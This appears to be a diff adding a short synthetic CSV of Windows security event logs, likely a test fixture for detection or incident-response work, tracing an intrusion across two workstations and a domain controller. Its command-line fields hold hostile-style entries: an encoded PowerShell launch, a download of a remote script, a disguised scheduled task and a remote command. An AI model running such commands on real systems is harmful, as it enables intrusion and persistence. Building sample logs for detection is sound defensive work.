@@ -1,0 +1,9 @@
+timestamp,host,event_id,user,process,command_line,src_ip,dst_ip,message
+2026-01-10 10:14:02,WS-01,4688,user1,powershell.exe,powershell.exe -enc SQBFAFgA,10.0.0.5,203.0.113.10,Process creation
+2026-01-10 10:14:05,WS-01,3,user1,powershell.exe,,10.0.0.5,203.0.113.10,Network connection
+2026-01-10 10:14:30,WS-01,4104,user1,powershell.exe,Invoke-WebRequest http://example.org/a.ps1,10.0.0.5,203.0.113.10,Script block logging
+2026-01-10 10:15:10,WS-01,4688,user1,schtasks.exe,schtasks /create /tn Updater /tr cmd.exe,10.0.0.5,,
+2026-01-10 10:15:11,WS-01,106,user1,TaskScheduler,,10.0.0.5,,Task registered
+2026-01-10 10:16:40,DC-01,4624,user1,,,10.0.0.5,10.0.0.10,Network logon
+2026-01-10 10:16:45,DC-01,4768,user1,,,10.0.0.5,10.0.0.10,Kerberos TGT requested
+2026-01-10 10:17:00,WS-02,4688,user1,cmd.exe,cmd.exe /c whoami,10.0.0.5,10.0.0.20,Remote process
